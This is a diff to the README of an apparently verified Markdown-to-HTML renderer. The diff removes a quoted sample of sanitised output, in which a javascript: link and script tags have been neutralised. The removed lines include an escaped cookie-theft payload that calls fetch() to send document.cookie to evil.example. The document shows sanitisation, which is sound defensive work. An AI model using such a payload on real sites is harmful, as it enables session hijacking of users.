@@ -19,12 +19,6 @@ The preview above is silent. The film with its music is [`demo/rattle-markdown-d
 ![A Markdown post with three attacks in it, beside the HTML that the verified build wrote: the javascript:
 link became href="", and the script and img tags became plain text](examples/attack.png)
 
-Its first three lines, exactly as the verified build wrote them, as GitHub shows them:
-
-<h1>Free prize, click below</h1>
-<p><a href="">Claim it</a>
-&lt;script&gt;fetch(&quot;https://evil.example/?c=&quot; + document.cookie)&lt;/script&gt;</p>
-
 More examples, each with its input, its real output and a picture of both, are in [`examples/`](examples/).
 
 ## The safety promise
